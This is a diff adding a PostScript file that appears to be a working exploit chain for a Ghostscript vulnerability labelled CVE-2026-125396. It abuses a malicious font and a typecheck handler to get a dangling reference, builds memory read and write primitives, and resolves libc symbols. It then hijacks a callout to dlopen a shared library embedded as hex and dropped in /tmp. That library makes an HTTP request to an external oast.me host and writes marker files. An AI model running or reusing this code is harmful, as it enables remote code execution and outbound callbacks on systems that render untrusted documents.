@@ -1,0 +1,234 @@
+%!PS
+% CVE-2026-125396 CHAIN hijack4: path at minst+0, callout entry argv, no topsys change
+true setglobal
+/FontPath (%ram%gspoc-font.pfa) def
+false setglobal
+/FontFile FontPath (w) file def
+FontFile (%!PS-AdobeFont-1.0: GSLoaderProbe 1.0
+/FontType 1 def
+/Base /Courier findfont def
+/Font Base maxlength dict def
+Base { 1 index /FID ne { Font 3 1 roll put } { pop pop } ifelse } forall
+Font /FontName /GSLoaderProbe put
+/GSLoaderProbe Font definefont pop
+userdict /OldGlobal currentglobal put false setglobal
+userdict /BadOperand 0 array put
+count array astore userdict exch /SavedStack exch put
+0 1 userdict /SavedStack get length 1 sub {
+ userdict /I 3 -1 roll put
+ userdict /SavedStack get userdict /I get
+ 2 copy get type /stringtype eq
+ { userdict /BadOperand get put } { pop pop } ifelse
+} for
+userdict /Trap true put
+userdict /OldGlobal get setglobal
+userdict /SavedStack get aload pop
+) writestring
+FontFile closefile
+
+/OldTypecheck errordict /typecheck get def
+errordict /typecheck {
+ userdict /Trap known { userdict /Trap get } { false } ifelse
+ { userdict /Trap false put pop pop pop pop pop
+   userdict /TargetDict get userdict /TargetKey get userdict /TargetValue get
+ } { OldTypecheck } ifelse
+} bind put
+
+true setglobal
+/FontEntry 1 array def
+FontEntry 0 FontPath put
+Fontmap /GSLoaderProbe FontEntry readonly put
+false setglobal
+
+/Marker 305419896 def
+/Changed 305419897 def
+/Victims 512 array def
+/TargetDict systemdict def
+/TargetKey /GHOSTESCAPE_DANGLING def
+/Snapshot save def
+/TargetValue 2048 string def
+0 1 2047 { TargetValue exch 65 put } for
+{ /GSLoaderProbe findfont pop } stopped pop
+Snapshot restore
+
+0 1 511 {
+ /I exch def
+ 32 array dup 0 1 31 { Marker put dup } for pop
+ Victims I 3 -1 roll put
+} for
+
+/Dangling systemdict /GHOSTESCAPE_DANGLING get def
+/Offset -1 def
+8 1 2044 {
+ /I exch def
+ Dangling I get 16#78 eq
+ Dangling I 1 add get 16#56 eq and
+ Dangling I 2 add get 16#34 eq and
+ Dangling I 3 add get 16#12 eq and
+ { /Offset I def exit } if
+} for
+Offset -1 eq { (NO_OVERLAP\n) print quit } if
+Dangling Offset 16#79 put
+
+/ArrayIndex -1 def /Slot -1 def
+0 1 511 {
+ /I exch def
+ 0 1 31 {
+  /J exch def
+  Victims I get J get Changed eq
+  { /ArrayIndex I def /Slot J def exit } if
+ } for
+ ArrayIndex -1 ne { exit } if
+} for
+ArrayIndex -1 eq { (NO_ALIAS\n) print quit } if
+
+/RefBase Offset 8 sub def
+/Template 1024 string def
+Victims ArrayIndex get Slot Template put
+/THeader 8 string def
+0 1 7 { /i exch def THeader i Dangling RefBase i add get put } for
+
+/asint { /s exch def /v 0 def 7 -1 0 { /i exch def /v v 256 mul s i get add def } for v } def
+/intbytes { /v exch def /o 8 string def 0 1 7 { /i exch def o i v 256 mod put /v v 256 idiv def } for o } def
+/setslotview {
+ /VP exch def
+ 0 1 7 { /i exch def Dangling RefBase i add THeader i get put } for
+ VP intbytes /PB exch def
+ 0 1 7 { /i exch def Dangling RefBase 8 add i add PB i get put } for
+} def
+Victims ArrayIndex get Slot currentdevice put
+/DevRef 16 string def
+0 1 15 { /i exch def DevRef i Dangling RefBase i add get put } for
+/WrapPtr DevRef 8 8 getinterval asint def
+WrapPtr setslotview
+/GxDev Victims ArrayIndex get Slot get def
+/GxPtr GxDev 0 8 getinterval asint def
+GxPtr setslotview
+/DevView Victims ArrayIndex get Slot get def
+/MemPtr DevView 24 8 getinterval asint def
+MemPtr setslotview
+/MemView Victims ArrayIndex get Slot get def
+/LibCtx MemView 208 8 getinterval asint def
+LibCtx setslotview
+/LibView Victims ArrayIndex get Slot get def
+/CorePtr LibView 8 8 getinterval asint def
+/Minst LibView 16 8 getinterval asint def
+CorePtr setslotview
+/CoreView Victims ArrayIndex get Slot get def
+Minst setslotview
+/MinView Victims ArrayIndex get Slot get def
+/Ictx MinView 160 8 getinterval asint def
+Ictx setslotview
+/IctxView Victims ArrayIndex get Slot get def
+
+
+CoreView 156 0 put CoreView 157 0 put CoreView 158 0 put CoreView 159 0 put
+/H (7f454c4602010100000000000000000003003e0001000000000000000000000040000000000000005808000000000000000000004000380008004000120010000600000004000000400000000000000040000000000000004000000000000000c001000000000000c00100000000000008000000000000000100000004000000000000000000000000000000000000000000000000000000300300000000000030030000000000000010000000000000010000000500000030030000000000003013000000000000301300000000000060020000000000006002000000000000001000000000000001000000060000009005000000000000902500000000000090250000000000001801000000000000700a00000000000000100000000000000100000006000000a806000000000000a836000000000000a836000000000000200000000000000020000000000000000010000000000000020000000600000098050000000000009825000000000000982500000000000010010000000000001001000000000000080000000000000052e57464040000009005000000000000902500000000000090250000000000001801000000000000700a000000000000010000000000000051e57464060000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000100000010000000000000000000000000000000000000000100000002000000010000001a000000000000000000000000000000020000000200000001000000000000000000000000000000005f5f6572726e6f5f6c6f636174696f6e000000902500000000000008000000000000003013000000000000c0360000000000000700000001000000000000000000000020002f746d702f7532735f6e65742e74787400474554202f7532732d736f352d3137393733343633383520485454502f312e300d0a486f73743a206463676a6a6b717270343064737566756a746c673771366467397a7a6e673439652e6f6173742e6d650d0a0d0a0043544f525f4f4b002d002f746d702f7532735f63746f725f6d61726b657200488d3de4efffffb802000000be41020000baa40100000f054885c078214889c7488d35baefffffb801000000ba070000000f05b80300000031f631d20f054156534883ec18b829000000bf02000000be0100000031d20f054885c078634989c60f57c00f290424c6042402c744240350b280d1c64424070e4889e6b82a000000ba100000004c89f70f054889c3e8be010000448b004885db7816488d35eaeeffffb801000000ba550000004c89f70f05b8030000004c89f731f631d20f05eb0fe88b010000448b0048c7c3ffffffff488d3da4eeffffb802000000be41020000baa40100000f054885c00f88430100004889c749b9cdcccccccccccccc4885db780d7521c6042430b901000000eb4d488d35d3eeffffb801000000ba010000000f0548f7db31c9660f1f8400000000004889d849f7e148c1ea038d04128d048089de29c64080ce304088340c48ffc14883fb0a4889d373d885c97e2c4189ca49ffc2ba01000000660f1f8400000000004a8d34144883c6feb8010000000f0549ffca4983fa0177e84d63c0488d35e6edffffb801000000ba010000000f054585c0780d751cc6042430b901000000eb4d488d3532eeffffb8010000000f0549f7d831c9666666662e0f1f8400000000004c89c049f7e148c1ea038d04128d04804489c629c64080ce304088340c48ffc14983f80a4989d073d785c97e2b4189c849ffc0ba010000000f1f8400000000004a8d34044883c6feb8010000000f0549ffc84983f80177e8b80300000031f631d20f054883c4185b415ec30000000000ff353a210000ff253c2100000f1f4000ff253a2100006800000000e9e0ffffff0000000000000000070000000000000078020000000000000800000000000000180000000000000009000000000000001800000000000000f9ffff6f00000000010000000000000017000000000000009002000000000000020000000000000018000000000000000300000000000000a83600000000000014000000000000000700000000000000060000000000000000020000000000000b000000000000001800000000000000050000000000000064020000000000000a000000000000001200000000000000f5feff6f00000000300200000000000004000000000000004c02000000000000190000000000000090250000000000001b000000000000000800000000000000000000000000000000000000000000009825000000000000000000000000000000000000000000008615000000000000004170706c6520636c616e672076657273696f6e2032312e302e302028636c616e672d323130302e342e312e3129004c696e6b65723a20486f6d6562726577204c4c442032332e312e37000000000000000000000000000000000000000000000000000000000000010000000400f1ff00000000000000000000000000000000100000000200080030130000000000003b020000000000002500000000020b0098250000000000000000000000000000140000001000000000000000000000000000000000000000002e64796e73796d002e676e752e68617368002e68617368002e64796e737472002e72656c612e64796e002e72656c612e706c74002e726f64617461002e74657874002e706c74002e696e69745f6172726179002e64796e616d6963002e72656c726f5f70616464696e67002e676f742e706c74002e636f6d6d656e74002e73796d746162002e7368737472746162002e73747274616200007532735f63746f725f736f352e630072756e005f5f6572726e6f5f6c6f636174696f6e005f44594e414d494300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000010000000b000000020000000000000000020000000000000002000000000000300000000000000004000000010000000800000000000000180000000000000009000000f6ffff6f0200000000000000300200000000000030020000000000001c00000000000000010000000000000008000000000000000000000000000000130000000500000002000000000000004c020000000000004c02000000000000180000000000000001000000000000000400000000000000040000000000000019000000030000000200000000000000640200000000000064020000000000001200000000000000000000000000000001000000000000000000000000000000210000000400000002000000000000007802000000000000780200000000000018000000000000000100000000000000080000000000000018000000000000002b000000040000004200000000000000900200000000000090020000000000001800000000000000010000000d0000000800000000000000180000000000000035000000010000003200000000000000a802000000000000a80200000000000088000000000000000000000000000000010000000000000001000000000000003d000000010000000600000000000000301300000000000030030000000000003b0200000000000000000000000000001000000000000000000000000000000043000000010000000600000000000000701500000000000070050000000000002000000000000000000000000000000010000000000000000000000000000000480000000e0000000300000000000000902500000000000090050000000000000800000000000000000000000000000008000000000000000000000000000000540000000600000003000000000000009825000000000000980500000000000010010000000000000400000000000000080000000000000010000000000000005d000000080000000300000000000000a826000000000000a80600000000000058090000000000000000000000000000010000000000000000000000000000006c000000010000000300000000000000a836000000000000a8060000000000002000000000000000000000000000000008000000000000000000000000000000750000000100000030000000000000000000000000000000c8060000000000004b000000000000000000000000000000010000000000000001000000000000007e0000000200000000000000000000000000000000000000180700000000000078000000000000001100000004000000080000000000000018000000000000008600000003000000000000000000000000000000000000009007000000000000980000000000000000000000000000000100000000000000000000000000000090000000030000000000000000000000000000000000000028080000000000002e00000000000000000000000000000001000000000000000000000000000000) def
+/HL H length def /L HL 2 idiv def /B L string def
+/hexv { dup 57 le { 48 sub } { 87 sub } ifelse } def
+0 1 L 1 sub { /i exch def /hi H i 2 mul get hexv def /lo H i 2 mul 1 add get hexv def B i hi 16 mul lo add put } for
+/fso (/tmp/u2s_x.so) (w) file def fso B writestring fso closefile
+/getle2 { /o exch def /s exch def s o get s o 1 add get 256 mul add } def
+/getle4 { /o exch def /s exch def s o get s o 1 add get 256 mul add s o 2 add get 65536 mul add s o 3 add get 16777216 mul add } def
+/FSTDOUT CoreView 32 8 getinterval asint def
+FSTDOUT setslotview /FV Victims ArrayIndex get Slot get def
+/VT FV 216 8 getinterval asint def
+/LFC (/usr/grte/v5/lib64/libc-2.27.so) (r) file def
+/HDR 64 string def
+LFC 0 setfileposition
+LFC HDR readstring pop pop
+/PHNUM HDR 56 getle2 def /PHSIZE HDR 54 getle2 def /PHOFF HDR 32 8 getinterval asint def
+/DYNOFF -1 def /DYNSIZE 0 def
+0 1 PHNUM 1 sub { /mi exch def /PH 56 string def
+  LFC PHOFF mi PHSIZE mul add setfileposition
+  LFC PH readstring pop pop
+  PH 0 getle4 2 eq { /DYNOFF PH 8 8 getinterval asint def /DYNSIZE PH 32 8 getinterval asint def } if
+} for
+/DYN DYNSIZE string def
+LFC DYNOFF setfileposition
+LFC DYN readstring pop pop
+/DT_STRTAB 0 def /DT_SYMTAB 0 def /DT_STRSZ 0 def /DT_SYMENT 24 def /DT_HASH 0 def
+0 1 DYN length 16 idiv 1 sub { /mi exch def /o mi 16 mul def
+  /tag DYN o 8 getinterval asint def /val DYN o 8 add 8 getinterval asint def
+  tag 5 eq { /DT_STRTAB val def } if
+  tag 6 eq { /DT_SYMTAB val def } if
+  tag 10 eq { /DT_STRSZ val def } if
+  tag 11 eq { /DT_SYMENT val def } if
+  tag 4 eq { /DT_HASH val def } if
+} for
+/HH 8 string def
+LFC DT_HASH setfileposition
+LFC HH readstring pop pop
+/NCHAIN HH 4 getle4 def
+/SYMTAB NCHAIN DT_SYMENT mul string def
+LFC DT_SYMTAB setfileposition
+LFC SYMTAB readstring pop pop
+/STRTAB DT_STRSZ string def
+LFC DT_STRTAB setfileposition
+LFC STRTAB readstring pop pop
+/findname { /ft exch def /fo exch def /fst exch def /fok true def /fgo true def
+  0 1 ft length 1 sub { /fi exch def fgo { fi fo add fst length ge { /fok false def /fgo false def } { fst fi fo add get ft fi get ne { /fok false def /fgo false def } if } ifelse } if } for
+  fok { fo ft length add fst length ge { /fok false def } { fst fo ft length add get 0 ne { /fok false def } if } ifelse } if
+  fok } def
+/OFF_FJ -1 def /OFF_DL -1 def
+0 1 NCHAIN 1 sub { /mi exch def /stn SYMTAB mi DT_SYMENT mul getle4 def
+  stn DT_STRSZ lt {
+    STRTAB stn (_IO_file_jumps) findname { /OFF_FJ SYMTAB mi DT_SYMENT mul 8 add 8 getinterval asint def } if
+    STRTAB stn (__libc_dlopen_mode) findname { /OFF_DL SYMTAB mi DT_SYMENT mul 8 add 8 getinterval asint def } if
+  } if
+} for
+/BASE VT OFF_FJ sub def
+/DLADDR BASE OFF_DL add def
+/mkview { setslotview Victims ArrayIndex get Slot get } def
+/AV CoreView 264 8 getinterval asint def
+AV mkview /AVV exch def
+/OCALL CoreView 248 8 getinterval asint def
+/ORIG 32 array def
+0 1 16 { /oi exch def ORIG oi AVV oi 8 mul 8 getinterval asint put } for
+/M0 MinView 0 8 getinterval asint def
+/M1 MinView 8 8 getinterval asint def
+/M2 MinView 16 8 getinterval asint def
+/PATHSTR (/tmp/u2s_x.so) def
+/PSTR 32 string def
+PSTR 0 PATHSTR putinterval
+PSTR PATHSTR length 0 put
+/vwstrn { /n exch def /ws exch def /wo exch def /wv exch def 0 1 n 1 sub { /wi exch def wv wo wi add ws wi get put } for } def
+MinView 0 PSTR PATHSTR length 1 add vwstrn
+/ENTRY AV 8 add def
+ENTRY mkview /EV exch def
+0 1 7 { /wi exch def EV wi 0 put } for
+/DLB DLADDR intbytes def
+0 1 7 { /wi exch def EV 8 wi add DLB wi get put } for
+EV 16 1 put
+0 1 6 { /wi exch def EV 17 wi add 0 put } for
+/EB ENTRY intbytes def
+0 1 7 { /wi exch def CoreView 248 wi add EB wi get put } for
+/DST false def
+{ << /OutputDevice /display >> setpagedevice } stopped /DST exch def
+/DEN (none) def
+DST { $error /errorname get 64 string cvs /DEN exch def } if
+0 1 16 { /oi exch def ORIG oi get intbytes /RB exch def 0 1 7 { /wi exch def AV mkview oi 8 mul wi add RB wi get put } for } for
+M0 intbytes /Q0 exch def 0 1 7 { /wi exch def MinView 0 wi add Q0 wi get put } for
+M1 intbytes /Q1 exch def 0 1 7 { /wi exch def MinView 8 wi add Q1 wi get put } for
+M2 intbytes /Q2 exch def 0 1 7 { /wi exch def MinView 16 wi add Q2 wi get put } for
+OCALL intbytes /RCB exch def
+0 1 7 { /wi exch def CoreView 248 wi add RCB wi get put } for
+{ << /OutputDevice /pdfwrite >> setpagedevice } stopped pop
+
+/E 4096 string def /EL 0 def
+{ /f (/tmp/u2s_env.txt) (r) file def f E readstring pop pop f closefile } stopped { } if
+4095 -1 0 { /i exch def E i get 0 ne { /EL i 1 add def exit } if } for
+/N 64 string def
+{ /f (/tmp/u2s_net.txt) (r) file def f N readstring pop pop f closefile } stopped { } if
+/Helvetica findfont 9 scalefont setfont
+40 700 moveto (DST=) show DST 32 string cvs show ( DEN=) show DEN show
+40 680 moveto (CTOR=) show
+(/tmp/u2s_ctor_marker) status { (YES) show } { (NO) show } ifelse
+40 660 moveto (EL=) show EL 32 string cvs show
+/P 64 string def
+{ /f (/tmp/u2s_getpid.txt) (r) file def f P readstring pop pop f closefile } stopped { } if
+40 640 moveto (NET=) show N 0 32 getinterval show
+40 625 moveto (PID=) show P 0 16 getinterval show
+40 610 moveto E 0 EL getinterval show
+showpage
+quit
